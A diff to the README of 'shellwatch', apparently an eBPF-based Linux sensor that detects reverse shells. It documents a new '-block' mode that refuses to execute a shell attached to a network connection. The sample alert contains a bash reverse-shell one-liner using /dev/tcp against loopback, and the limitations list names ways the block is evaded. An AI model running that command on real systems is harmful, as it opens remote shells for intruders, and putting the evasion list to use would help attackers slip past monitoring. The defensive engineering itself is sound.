@@ -42,6 +42,15 @@ Some programs are in one of those states by design: a service that inetd or syst
 $ sudo bin/shellwatch run -exceptions /etc/shellwatch/exceptions.yaml
 ```
 
+The sensor can also refuse that first shell instead of only reporting it. `-block` is off unless asked for and needs the BPF security module, which `doctor` looks for. Here `bash -i >& /dev/tcp/127.0.0.1/4444 0>&1` was typed in a virtual machine with kernel 6.12:
+
+```console
+$ sudo bin/shellwatch run -block
+17:57:22.815295 alert incident=1 change=opened severity=critical rule=R1 name=direct-shell pid=97 ppid=96 uid=0 euid=0 comm="bash" file="/usr/bin/bash" args=["bash" "-c" "bash -i >& /dev/tcp/127.0.0.1/4444 0>&1"] stdio=[tcp:127.0.0.1:43548->127.0.0.1:4444 tcp:127.0.0.1:43548->127.0.0.1:4444 tcp:127.0.0.1:43548->127.0.0.1:4444] peer=127.0.0.1:4444 refused="/usr/bin/bash" because=file lineage=["init" "sh" "bash" "bash"] why=["standard input and output are a TCP socket connected to 127.0.0.1 port 4444" "the program it asked to run is named like a shell or a script interpreter: bash" "the execution was refused"]
+```
+
+The process of the alert is the one that asked, and `refused` is the file it was not let run. The interactive bash never started: the caller got "Operation not permitted" and went on. Nothing is killed, and nothing is refused that the alert would not have called critical. [docs/detections/R1-direct-shell.md](docs/detections/R1-direct-shell.md#refusing-the-shell)
+
 For the tools that collect logs, `-output ecs` writes each alert as a line of JSON with the field names of the Elastic Common Schema: the process and its parent, the file, both ends of the connection, the rule and the technique of MITRE ATT&CK. `-output ocsf` writes the same as a Detection Finding of the Open Cybersecurity Schema Framework, and the tests check what it writes against the schema. [docs/alerts.md](docs/alerts.md)
 
 Live, the sensor is quiet until something is wrong. `-show` adds the events it is working from:
@@ -81,6 +90,7 @@ $ sudo bin/shellwatch run -show fork,exec,exit
 | `code` | A process that has privileges because a program gave them to it is about to run code from a file that is not of root, or that somebody else can write. Once for each process and file | The same facts as `fork`, the file with its owner, its group, its mode and its path, and the program that gave the privileges |
 | `helpers` | Once, when the sensor starts | The paths of the programs that the kernel is set up to start by itself, such as `modprobe` and the one that takes crashes |
 | `cgroup`, `cgroup_gone` | A control group is created or removed, and once for every group that already existed | Its id and its path, which is what ties a process to its container |
+| `refused` | Only with `run -block`: the kernel did not let a process execute a file, because it would have been a shell whose standard input and output are a connection | The same facts as `fork` about the process that asked, the file it asked for (device and inode, owner, group, mode and size, and the name it has in its directory), the path it gave, and which of the two reasons it was |
 | `loss` | The kernel had to drop records because the ring buffer was full | How many, by kind of event |
 
 The hooks are attached before the snapshot is taken, so a process born in between is seen twice instead of not at all.
@@ -109,6 +119,7 @@ $ sudo bin/shellwatch doctor
 [ok]   Capabilities              CAP_SYS_ADMIN is effective
 ...
 [ok]   Sensor programs           the kernel verifier accepts them
+[ok]   Blocking                  possible: the BPF security module is active and the kernel accepts the programs that refuse an execution
 
 The sensor can run here.
 ```
@@ -186,6 +197,8 @@ The other side is measured too. A [benign suite](docs/benign.md) of 21 scenarios
 | Untrusted program | When the execution of a program makes a process root, or gives it a capability that leads there: does the program, or its directory, belong to somebody other than root, or can anybody write there | **detects** (P4) |
 | Unexpected helper | For every program that the kernel starts by itself: is it one that it was set up to start, and does only root control the file | **detects** (P5) |
 
+The sensor reports, and one thing it can also stop. With `run -block` the kernel refuses the execution that the first detection calls critical, a shell whose standard input and output are a connection, before the shell runs. It is off unless asked for, it needs the BPF security module, and it refuses nothing that the detection would not have called critical. That includes the few harmless things that the detection calls critical, such as a script read by dash that gives one program a connection. What it stops and what it does not is measured in [the evasion matrix](docs/evasion.md#refusing-the-shell); the reasons are in [ADR 0023](docs/adr/0023-a-shell-on-a-connection-can-be-refused-before-it-runs.md).
+
 Each detection has [a sheet](docs/detections/README.md) with what it looks at, what it misses, how to test it and what to do about an alert. Alongside them: a [threat model](docs/threat-model.md); the [evasion matrix](docs/evasion.md), which grows with each of them; a [comparison with Falco, Tetragon and Tracee](docs/comparison.md) on the same set of attacks; the public exploits of [two real vulnerabilities](docs/cve.md), in `sudo` and in glibc, both detected on the six kernels; and [what it costs](docs/performance.md): about 50 µs for each program that starts, and around 1 % more time to compile C.
 
 ## Limitations today
@@ -201,6 +214,9 @@ Each detection has [a sheet](docs/detections/README.md) with what it looks at, w
 - The path of an execution is the one given to `execve`, so it can be relative; the file that actually runs is identified by device and inode. Arguments are cut at 512 bytes and paths at 255, and the cut is marked.
 - The arguments of processes that were already running when the sensor started are read from `/proc`, where the process itself can rewrite them, and only their first 512 bytes.
 - Descriptors 0, 1 and 2 are read when a process is created, when it executes and when the sensor starts. One that changes in between is not seen until the next of those moments, so a program that puts a socket on its own descriptors and never creates a process is not detected until it runs its first program. [docs/evasion.md](docs/evasion.md)
+- `run -block` stops the shell and not the attacker. A shell that already has the connection keeps its built-in commands, a copy of the shell under another name is reported and not refused, a relayed shell is not refused, and BusyBox is not. A program that an exception names is never refused, wherever it runs. [docs/evasion.md](docs/evasion.md#refusing-the-shell)
+- `run -block` can refuse a script that is not an attack. A script that gives one program a connection as its input and output, `program <&3 >&3`, is refused when dash reads it, which is the `sh` of Debian and Ubuntu: dash takes the connection itself for a moment, and the detection calls that critical with or without `-block`. The script gets the status 126 and the alert names the program. An exception that names the program lets it run. [docs/detections/R1-direct-shell.md](docs/detections/R1-direct-shell.md#refusing-the-shell)
+- `run -block` needs a kernel with the BPF security module active (`bpf` in `/sys/kernel/security/lsm`), which Ubuntu, among others, does not have by default. Without it the sensor does not start with `-block`, and says why. While the sensor is stopped nothing is refused.
 - The two ends of a socket are reported for IPv4 and IPv6 only. Any other socket is reported by its family.
 - Container context comes from the unified control group hierarchy (cgroup v2). On a machine that only uses the old hierarchies a process is not tied to its container.
 - A process is tied to its container by the name of its control group, which is chosen by whoever may create groups, and the names in a lineage are chosen by the processes themselves. Both say where to look; neither is proof.
